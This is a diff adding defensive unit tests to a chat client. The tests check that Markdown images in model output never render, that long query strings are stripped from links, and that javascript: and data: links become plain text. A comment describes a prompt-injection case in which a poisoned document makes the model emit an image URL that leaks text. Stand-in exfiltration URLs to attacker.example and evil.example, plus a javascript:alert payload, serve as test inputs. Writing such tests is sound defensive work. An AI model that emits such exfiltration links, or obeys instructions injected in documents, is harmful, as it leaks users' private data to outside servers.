@@ -107,6 +107,73 @@ describe('ChatClient', () => {
     expect(container.textContent).not.toContain(chunkId);
   });
 
+  // Security: a poisoned document can tell the model to emit a
+  // Markdown image whose URL carries document text. Rendering it as <img>
+  // would make the browser send that text to an outside server with no click.
+  it('never renders model-output images, so no request leaves the browser', () => {
+    const exfil = 'https://attacker.example/c.png?q=secret-contract-text';
+    const md = {
+      ...assistantMsg,
+      content: `Here you go ![logo](${exfil}) and a reference ![alt][r]\n\n[r]: ${exfil}`,
+    } as Message;
+    vi.mocked(useChatStream).mockReturnValue(streamState({ status: 'idle' }));
+    const { container } = render(
+      <ChatClient chatId="c1" initialMessages={[md]} autoSendContent={null} />,
+    );
+    expect(container.querySelectorAll('img')).toHaveLength(0);
+    // Nothing on the page points the browser at the image URL.
+    expect(container.innerHTML).not.toContain('src=');
+    // The user can still see that the answer tried to show an image.
+    expect(container.textContent).toContain('[image: logo]');
+  });
+
+  it('also blocks images while the answer is still streaming', () => {
+    vi.mocked(useChatStream).mockReturnValue(
+      streamState({
+        status: 'streaming',
+        content: '![x](https://attacker.example/p.png?d=leak)',
+      }),
+    );
+    const { container } = render(
+      <ChatClient chatId="c1" initialMessages={[]} autoSendContent={null} />,
+    );
+    expect(container.querySelectorAll('img')).toHaveLength(0);
+  });
+
+  // Security: links need a click, but the user should see where a
+  // link goes, and a long query string (a likely data payload) is dropped.
+  it('shows the destination host of outside links and drops long query strings', () => {
+    const longQuery = 'x'.repeat(200);
+    const md = {
+      ...assistantMsg,
+      content: `See [the docs](https://example.com/guide) or [click here](https://evil.example/c?d=${longQuery}).`,
+    } as Message;
+    vi.mocked(useChatStream).mockReturnValue(streamState({ status: 'idle' }));
+    const { container } = render(
+      <ChatClient chatId="c1" initialMessages={[md]} autoSendContent={null} />,
+    );
+    const links = [...container.querySelectorAll('a')];
+    expect(links).toHaveLength(2);
+    expect(links[0]!.getAttribute('href')).toBe('https://example.com/guide');
+    expect(links[0]!.textContent).toContain('example.com');
+    expect(links[1]!.getAttribute('href')).toBe('https://evil.example/c');
+    expect(links[1]!.textContent).toContain('evil.example');
+    expect(container.innerHTML).not.toContain(longQuery);
+  });
+
+  it('renders links with unsafe schemes as plain text', () => {
+    const md = {
+      ...assistantMsg,
+      content: 'Try [this](javascript:alert(1)) or [that](data:text/html,hi).',
+    } as Message;
+    vi.mocked(useChatStream).mockReturnValue(streamState({ status: 'idle' }));
+    const { container } = render(
+      <ChatClient chatId="c1" initialMessages={[md]} autoSendContent={null} />,
+    );
+    expect(container.querySelectorAll('a')).toHaveLength(0);
+    expect(container.textContent).toContain('this');
+  });
+
   it('auto-send renders exactly one user message and starts the stream once', () => {
     // Regression: with the new-chat fix, initialMessages is empty, so the single
     // optimistic user message must be the only one (no duplicate).
